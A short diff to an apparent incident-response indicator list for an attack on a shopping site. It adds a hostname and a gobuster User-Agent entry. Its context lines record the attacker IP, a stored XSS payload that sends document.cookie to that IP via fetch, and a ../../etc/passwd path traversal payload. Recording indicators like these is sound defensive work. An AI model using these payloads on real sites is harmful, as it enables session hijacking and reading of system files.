@@ -2,9 +2,11 @@
 ipv4,111.224.180.128,attacker
 ipv4,73.124.17.52,targeted web server
 ipv4,135.143.142.5,administrator client
+hostname,shopsphere.com,targeted web site (Host header)
 uri,/reviews.php,stored XSS page
 uri,/admin/log_viewer.php,path traversal script
 url,http://111.224.180.128/,exfiltration endpoint in XSS payload
-tool,gobuster,directory brute-forcing tool
+tool,gobuster/3.6,directory brute-forcing tool (User-Agent)
 payload,"fetch('http://111.224.180.128/' + document.cookie)",XSS payload
 payload,../../../../../etc/passwd,path traversal payload
+
